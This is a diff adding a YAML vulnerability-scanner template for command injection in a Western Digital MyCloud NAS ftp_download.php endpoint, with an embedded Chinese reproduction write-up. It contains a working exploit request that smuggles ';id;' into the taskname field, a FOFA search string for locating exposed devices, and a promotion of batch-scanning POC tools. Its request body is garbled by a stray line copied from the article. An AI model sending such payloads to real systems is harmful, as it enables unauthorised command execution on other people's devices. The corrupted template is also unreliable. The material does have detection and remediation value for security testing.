@@ -1,0 +1,161 @@
+Id:
+VulnIde: 'vuln-Tss-1419-2'
+Name: '西部数码NAS ftp_download.php接口存在命令执行漏洞 附POC'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/web/addons/ftp_download.php'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      action=create&taskname=";id;"&host=127.0.0.1&user=test&pwd=test&dest_dir=/tmp&schedule=0&lang=en
+      6.POC&EXP
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: match
+    Content: '(?i)uid=\d+\([^)]{0,32}\)\s+gid=\d+\([^)]{0,32}\)'
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】西部数码NAS ftp_download.php接口存在命令执行漏洞 附POC
+
+
+
+
+
+
+
+
+  南风漏洞复现文库 
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+  免责声明：请勿利用文章内的相关技术从事非法测试，由于传播、利用此文所提供的信息或者工具而造成的任何直接或者间接的后果及损失，均由使用者本人负责，所产生的一切不良后果与文章作者无关。该文章仅供学习用途使用。
+
+  1. 西部数码NAS简介
+
+  微信公众号搜索：南风漏洞复现文库
+
+  该文章 南风漏洞复现文库 公众号首发
+
+  Western Digital MyCloud NAS是一款网络附加存储设备,旨在提供集中存储和共享解决方案。
+
+  2.漏洞描述
+
+  Western Digital MyCloud NAS是一款网络附加存储设备,旨在提供集中存储和共享解决方案。它允许用户在家中或办公室通过网络访问文件,支持多种设备的备份和共享。西部数码NAS ftp_download.php接口存在命令执行漏洞。
+
+  CVE编号:
+
+  CNNVD编号:
+
+  CNVD编号:
+
+  3.影响版本
+
+  西部数码NAS ftp_download.php接口存在命令执行漏洞
+
+  4.fofa查询语句
+
+  icon_hash="-1074357885"&& header="X-Powered-By: PHP/5.4.16"
+
+  5.漏洞复现
+
+  漏洞链接：http://xx.xx.xx.xx/web/addons/ftp_download.php
+
+  漏洞数据包：
+
+  POST /web/addons/ftp_download.php HTTP/1.1
+
+  Content-Type: application/x-www-form-urlencoded
+
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36
+
+  Host: xx.xx.xx.xx
+
+  Content-Length: 96
+
+  Connection: close
+
+  action=create&taskname=";id;"&host=127.0.0.1&user=test&pwd=test&dest_dir=/tmp&schedule=0&lang=en
+
+  6.POC&EXP
+
+  本期漏洞及往期漏洞的批量扫描POC及POC工具箱已经上传知识星球：南风网络安全
+
+  1: 更新poc批量扫描软件，承诺，一周更新8-14个插件吧，我会优先写使用量比较大程序漏洞。
+  【判定依据】载荷里执行的是 `id` 命令输出（uid=/gid=），响应体出现 `id` 命令的完整输出结构`uid=数字(用户名) gid=数字(组名)`——命令真的被执行并回显，是硬证据。
+  【已知边界】已用正则限定到真实输出格式（裸 `uid=` 会被任意页面命中）；无回显的目标应改用反连（oob）类模版。
+  【语料来源】xsssql（xsssql/aid-65915）
+Solution: |-
+  禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://xx.xx.xx.xx/web/addons/ftp_download.php'
+PocType: yaml
+PocNum: 1
+Hash: ""
